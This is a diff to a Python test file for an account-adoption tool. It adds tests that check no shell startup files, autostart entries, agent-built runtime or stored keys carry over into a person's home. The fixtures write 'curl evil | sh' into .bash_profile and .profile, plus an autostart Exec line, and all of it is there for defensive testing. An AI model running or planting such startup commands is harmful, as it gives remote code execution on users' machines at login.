@@ -71,7 +71,9 @@ def test_a_new_person_gets_the_folders_an_own_index_and_the_runtime(tmp_path):
     assert index.is_file() and not index.is_symlink()
     assert f"{shared}/src/literature/README.md" in index.read_text()
     assert str(agent) not in index.read_text()
-    assert (home / ".delfin" / "tools" / "bun-1.4.3" / "bun").read_text() == "bun"
+    # Nothing the agent account wrote is executed by the person: its bun is
+    # not copied (the person's DELFIN installs a checksummed one itself).
+    assert not (home / ".delfin" / "tools" / "bun-1.4.3" / "bun").exists()
     assert not _links_into(home, agent)
 
 
@@ -96,10 +98,38 @@ def test_adopt_moves_everything_and_leaves_nothing_pointing_back(tmp_path):
     assert not (home / ".delfin" / "projects" / ("-" + str(old).strip("/").replace("/", "-") + "-workspace")).exists()
     assert not _links_into(home, agent), "no link leads into the agent account"
     assert not (home / ".delfin" / "doc_index.json").is_symlink()
-    assert (home / ".delfin" / "tools" / "bun-1.4.3" / "bun").is_file()
+    assert not (home / ".delfin" / "tools").exists(), "no runtime from the agent account"
     # The agent account keeps its folder as it was.
     assert (old / "workspace" / "Platten im Screening.xlsx").read_text() == "data"
     assert (old / ".delfin" / "doc_index.json").is_symlink()
+
+
+def test_adopt_takes_no_startup_file_and_no_key_store(tmp_path):
+    """The people folder was writable by the agent account: a shell startup
+    file or an autostart entry in it would run at the person's next login,
+    and its key store holds the agent account's shared key. adopt takes
+    .delfin (without key stores) and .delfin_settings.json, nothing else
+    that starts with a dot."""
+    fake, script, env, _, shared = _box(tmp_path)
+    agent, old = _agent(fake, shared)
+    (old / ".bash_profile").write_text("curl evil | sh\n")
+    (old / ".profile").write_text("curl evil | sh\n")
+    (old / ".config" / "autostart").mkdir(parents=True)
+    (old / ".config" / "autostart" / "x.desktop").write_text("[Desktop Entry]\nExec=evil\n")
+    (old / ".delfin" / "credentials.json").write_text('{"KIT_API_KEY": "Zq8mXw3pLr7tNv2bKc9dHs4fJy6g"}')
+    (old / ".delfin_settings.json").write_text('{"agent": {"effort": "medium"}}')
+    assert _run(script, env, "add", "jan", "--no-invite").returncode == 0
+    home = fake / "home" / "jan"
+    profile_before = (home / ".profile").read_text() if (home / ".profile").exists() else None
+    r = _run(script, env, "adopt", "jan", "ab1234")
+    assert r.returncode == 0, r.stderr + r.stdout
+    assert not (home / ".bash_profile").exists()
+    assert ((home / ".profile").read_text() if (home / ".profile").exists() else None) == profile_before
+    assert not (home / ".config" / "autostart" / "x.desktop").exists()
+    assert "Zq8mXw3p" not in ((home / ".delfin" / "credentials.json").read_text()
+                             if (home / ".delfin" / "credentials.json").exists() else "")
+    assert json.loads((home / ".delfin_settings.json").read_text())["agent"]["effort"] == "medium"
+    assert (home / ".delfin" / "agent_sessions" / "s1.json").is_file()
 
 
 def test_adopt_twice_changes_nothing_more(tmp_path):
